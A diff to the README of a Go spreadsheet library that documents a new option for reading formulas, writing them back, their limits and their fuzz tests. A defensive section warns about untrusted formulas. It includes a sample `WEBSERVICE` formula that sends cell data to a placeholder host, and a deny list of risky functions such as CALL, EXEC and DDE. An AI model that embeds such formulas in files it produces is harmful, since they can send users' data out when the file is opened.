@@ -588,6 +588,7 @@ An HTML file reads each byte at most 17 times when you read all tables (nesting 
 | `NoTypes` | `false` | HTML tables and tab-separated text only. With `true`, each cell is text. The default gives numbers, `TRUE` and `FALSE`, and ISO dates. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
 | `MaxSharedStringBytes` | 268,435,456 | The limit for the shared string table. See below. 0 gives the default. |
 | `HeaderRow` | the first row with a value | `Objects` and `ReadObjects` only. The row number of the header. |
+| `Formulas` | `false` | With `true`, a formula cell of an `.xlsx` or SpreadsheetML sheet gives a formula value with the formula text and the saved result. See [Read formulas](#read-formulas). |
 
 The limits for the inflated bytes, for the size of the source, for the cell text and for the cell slots are not in `ReadOptions`. They apply to a whole workbook. Pass `WithMaxUncompressedBytes(limit)`, `WithMaxSourceBytes(limit)`, `WithMaxTextBytes(limit)` or `WithMaxCells(limit)` to `OpenWorkbook`, `OpenWorkbookReader` or `OpenWorkbookStream`. `ReadRows` and `ReadObjects` take them as last arguments. The limit for the inflated bytes is one budget of real inflated bytes for all zip entries of one open workbook. For an `.xls` file, it counts the bytes that the reader reads from the compound file streams. For an HTML, SpreadsheetML or tab-separated file, it counts the bytes that the reader reads from the file, in all passes. It counts the real bytes, not the sizes in the zip headers, because the sender of a file controls those sizes. A zip entry with a header size above the remaining budget fails at once. Past the budget, the reader stops with `CodeLimit`. A budget of 0 is valid: it refuses every entry that has data. Without the option, there is no limit. Use it for files from users.
 
@@ -609,7 +610,7 @@ defer workbook.Close()
 
 ### Values
 
-The reader uses the `Value` type of the writer. Use `Kind()`, `AsText`, `AsNumber`, `AsBool` and `AsTime`.
+The reader uses the `Value` type of the writer. Use `Kind()`, `AsText`, `AsNumber`, `AsBool`, `AsTime` and `AsFormula`.
 
 | In the file | You get |
 |---|---|
@@ -618,7 +619,7 @@ The reader uses the `Value` type of the writer. Use `Kind()`, `AsText`, `AsNumbe
 | Number with a date or time format | `ValueDate` (a `time.Time`), or `ValueNumber` with `SerialDates` |
 | `TRUE` or `FALSE` | `ValueBoolean` |
 | Error such as `#DIV/0!` | `ValueText` with the error text |
-| Formula | The result that the file saved. The reader gives no formula text. |
+| Formula | The result that the file saved. With `Formulas`, a `ValueFormula` value. See [Read formulas](#read-formulas). |
 | Empty cell | `ValueEmpty` |
 | SpreadsheetML `Number`, `String`, `Boolean`, `DateTime`, `Error` | A number (a date with a date style), text, a boolean, a date (`SerialDates` gives the serial number), text |
 | HTML and tab-separated text | Text, or a typed value. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
@@ -628,6 +629,90 @@ A time without a date gives a `time.Time` on 1899-12-30. The 1904 date system wo
 A `Text` value from a shared string points into the shared string table. If you keep it, you keep a chunk of approximately 64 KiB of the table. Copy the text with `strings.Clone` to avoid this.
 
 `ReadObject` has `Number`, `Keys`, `Values`, `Get(key)` and `Map()`. `Keys` and `Values` have the order of the header. All rows share the `Keys` slice. Do not change it. An empty header gives the column letter, for example `C`. A duplicate header gives `name_2`, `name_3`. Cells after the last header are not in the object. The reader skips rows before the header and rows with no value.
+
+### Read formulas
+
+By default, a formula cell gives its saved result. With `Formulas: true` in `ReadOptions`, each formula cell of `Rows`, `Objects`, `ReadRows` and `ReadObjects` gives a value of the kind `ValueFormula`. Other cells do not change.
+
+```go
+for row, err := range xlsx.ReadRows("in.xlsx", xlsx.ReadOptions{Formulas: true}) {
+	if err != nil {
+		return err
+	}
+	for column, value := range row.Values {
+		if formula, ok := value.AsFormula(); ok {
+			fmt.Println(row.Number, column, formula.Formula, formula.Result.Kind())
+		}
+	}
+}
+```
+
+`AsFormula` gives a `FormulaValue` with these fields:
+
+| Field | Meaning |
+|---|---|
+| `Formula` | The formula text in A1 notation, with no leading `=`, for example `SUM(B2:B9)`. The text is in en-US form: function names in English and `,` between arguments. |
+| `Result` | The saved result, typed as without the option: text, number, boolean, date or an error text. It is empty when the file has no saved result. |
+| `Array` | Only for an array formula: the range, for example `C2:C4`. The formula is in the top left cell of the range. The other cells of the range give plain values. |
+
+These formats give formulas:
+
+| Format | Formula text |
+|---|---|
+| `.xlsx` | Plain, shared and array formulas. The reader makes the text of each shared dependant. A cell of a data table gives its result only. |
+| SpreadsheetML 2003 | `ss:Formula` in R1C1 notation. The reader converts it to A1 for the real row and column of the cell. `ss:ArrayRange` gives `Array`. |
+| `.xls`, HTML, tab-separated text | These formats accept the option and give plain values, as before. |
+
+Rules:
+
+- A shared formula is one master cell and many cells that use its text. The reader moves each relative reference to the row and column of the cell. A reference with `$` does not move. Text in quotes and the name in `INDIRECT("A1")` are text, so they do not move. This is the same as Excel.
+- The reader keeps the master of each shared formula until its last row, so memory stays flat. It keeps 65,536 masters and 32 MiB of formula data at most. It counts 320 bytes for each master, 2 bytes for each UTF-16 unit of the text and 24 bytes for each reference. It copies the text of each master, so a master does not keep a block of the input.
+- A formula has 8,192 characters at most in `.xlsx` and 32,768 characters in SpreadsheetML (R1C1 text). This also applies to the text of a shared dependant after the shift. The writer cannot write a longer formula, and Excel cannot open one. The unit is the UTF-16 code unit, as in the npm package.
+- The formula text counts against `WithMaxTextBytes` or `WithMaxTextChars`, and against the 64 MiB text limit of one row. The shifted text of a dependant counts for the row limit. A row of 16,384 dependants cannot use more than 64 MiB.
+- The reader gives each row to your loop at once. It does not queue rows. Thus shared formulas that expand to long text cannot fill the memory. The npm limit of 4,194,304 characters for a queue is not needed here.
+- An array range must be a cell or a range such as `C2:C4`, with the formula in its top left cell. It must have 1,048,576 cells at most. A range cannot overlap another array range. A formula cannot be inside the range of another array formula. A file that breaks one of these rules causes `CodeBadValue`, because Excel changes such a file when it opens it.
+- A shared formula without a master before it, a bad `ref`, a bad shared index and a bad array range cause `CodeBadValue`. Past a limit, the reader stops with `CodeLimit`.
+- `Objects` and `ReadObjects` use the result of a formula cell in the header row as the key.
+- `XlsxToCSV`, `XlsxToJSON` and `XlsToXlsx` never read formulas, also when you set `Formulas`. They write the saved results, as before. The command line tool has no option for formulas.
+- Without the option, the output and the speed do not change. The benchmark `BenchmarkRead100k` gives the same time and the same allocations as in 0.11.0.
+
+#### Write the formulas again
+
+`WriteRows` and `WriteObjects` accept a formula value. Use `Cell{Value: value}`, or put a `FormulaValue` in the object. The writer writes a live formula with its saved result. A read, then a write of the same values keeps the formulas.
+
+```go
+for row, err := range xlsx.ReadRows("in.xlsx", xlsx.ReadOptions{Formulas: true}) {
+	if err != nil {
+		return err
+	}
+	cells := make([]xlsx.Cell, len(row.Values))
+	for column, value := range row.Values {
+		cells[column] = xlsx.Cell{Value: value}
+	}
+	if err := writer.WriteRows([]xlsx.Row{{Cells: cells}}); err != nil {
+		return err
+	}
+}
+```
+
+Make a formula value yourself with `Formula(text)`, `WithResult(result)` and `WithArray(range)`. `Value()` gives the `Value` for `Cell.Value`.
+
+```go
+{Value: xlsx.Formula("SUM(B2:B9)").WithResult(xlsx.Number(42)).Value()}
+{Value: xlsx.Formula("A2:A4*2").WithResult(xlsx.Number(2)).WithArray("C2:C4").Value()}
+```
+
+- The writer writes each shared formula as a plain formula in each cell.
+- An array formula needs `Array`. The writer writes `t="array"` and the range on the cell. The range is a cell or a range such as `C2:C4`. It must be in the sheet and have 1,048,576 cells at most. The formula must be in the top left cell of the range. Write the other cells of the range yourself, with plain values only. The writer refuses a range that overlaps an open array range, and a formula inside an open array range. It keeps one number for each column (64 KiB at most) to check this.
+- A cell cannot have a formula value and `Cell.Formula`. Use one of them.
+- A formula value with a text result is text. The writer does not change a text such as `42` to a number, also with `DetectNumbers`. A result such as `#N/A` makes an error cell (`t="e"`).
+- A formula that you write has 8,192 characters at most.
+
+#### Formulas from a file you do not trust
+
+A formula that you read from a file and write again is a live formula. Excel runs it when a user opens the new file. A formula such as `WEBSERVICE("https://example.com/?"&A1)` or `HYPERLINK(...)` can send data to a server or open a link. The reader never runs a formula, but the new file can.
+
+Before you write formulas from a file you do not trust, check each one. Read the file with `Formulas: true` and look at `Formula`. Remove the cell when the text has a function that you do not allow. Examples are `WEBSERVICE`, `HYPERLINK`, `CALL`, `REGISTER`, `EXEC` or `DDE`, or an external reference such as `[1]Sheet1!A1`. Write `Result` as a plain value instead of the formula value to keep the result and drop the formula.
 
 ### Read errors
 
@@ -665,6 +750,7 @@ The reader holds one block of 64 KiB of the sheet and one row. It reads the next
 | Sheet list and relationships | small | 4,096 sheets, 8,192 relationships |
 | One XML token (text, attribute) | kept only when incomplete at the end of a block | 1,048,576 bytes |
 | One row | 64 bytes for each cell, and its text | 16,384 cells, 64 MiB of text |
+| Shared formulas, only with `Formulas` | 320 bytes for each master, and its text and references, until the last row of the master | 65,536 masters, 32 MiB |
 | One zip entry | 2 buffers of 32 KiB and the inflate state. Nothing grows | stops when it inflates past its declared size |
 | All zip entries together | 1 counter | `WithMaxUncompressedBytes`, no limit by default |
 | Text that the workbook gives out | 1 counter | `WithMaxTextBytes`, no limit by default |
@@ -1073,7 +1159,7 @@ Row height:
 - **8,192 characters in a formula, 255 in a link, 255 in a dropdown list.** A longer text causes an error. A dropdown list from `ListFormula` has the formula limit.
 - **Pictures:** PNG, JPEG and GIF only. A picture has 16 MiB at most. The different pictures have 1 GiB at most. A workbook has 10,000 different pictures and 100,000 pictures at most. All limits are options. A workbook has at most 20,000 zip entries and 4,096 sheets, because the reader of this library refuses a bigger file. The output has 4,294,967,295 bytes at most. A zip entry has the same limit. More causes a `*WorkbookLimitError` with the code `LIMIT`.
 - **Charts:** 255 series for each chart, 64 charts for each sheet and 4,096 for each workbook. See [Charts](#charts).
-- **The reader gives cell values only.** It gives no styles, formulas, images or charts. See [Read files](#read-files) for the reader limits.
+- **The reader gives cell values, and formulas with `Formulas`.** It gives no styles, images or charts. See [Read files](#read-files) for the reader limits.
 - **The reader opens `.xlsx` files, Excel 97-2003 `.xls` files (BIFF8) without a password, HTML tables, SpreadsheetML 2003 files and tab-separated text.** Excel 5.0 and 95 files, Excel 2.x to 4.x files and password files cause an error. An `.xls` sheet has 65,536 rows and 256 columns. The text readers have the limits in [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text).
 - **No writer for `.xls`.** The library writes `.xlsx` files only.
 
@@ -1131,6 +1217,7 @@ npm run generate:xls
 npm run generate:text
 npm run generate:convert
 npm run generate:chart-range
+npm run generate:formulas
 ```
 
 `FuzzXLS` is a native fuzz test. Run it for 10 minutes after each change of the .xls reader:
@@ -1139,9 +1226,10 @@ npm run generate:chart-range
 go test -run '^$' -fuzz FuzzXLS -fuzztime 10m
 go test -run '^$' -fuzz FuzzTextWorkbook -fuzztime 10m
 go test -run '^$' -fuzz FuzzChartRange -fuzztime 3m
+go test -run '^$' -fuzz FuzzFormula -fuzztime 10m
 ```
 
-`FuzzTextWorkbook` does the same for the HTML, SpreadsheetML and tab-separated readers. Its seeds are the files in `testdata/read/text/files`. `TestTextWorkbookMutants` runs mutants of the seeds with a fixed seed on each test run.
+`FuzzTextWorkbook` does the same for the HTML, SpreadsheetML and tab-separated readers. Its seeds are the files in `testdata/read/text/files`. `TestTextWorkbookMutants` runs mutants of the seeds with a fixed seed on each test run. `FuzzFormula` changes the formula text and the formula elements of `.xlsx` and SpreadsheetML files. It checks three things. The tokenizer keeps each text that has no reference. A read with `Formulas` gives the same results as a read without it. All errors are `*ReadError`. `TestFormulaMutants` runs 4,000 mutants on each test run. `TestFormulaConformance` compares the formula values with the npm package for each file in `testdata/formulas/files`.
 
 Read [`AGENTS.md`](AGENTS.md) and [`MEMORY.md`](MEMORY.md) before you change the code.
 
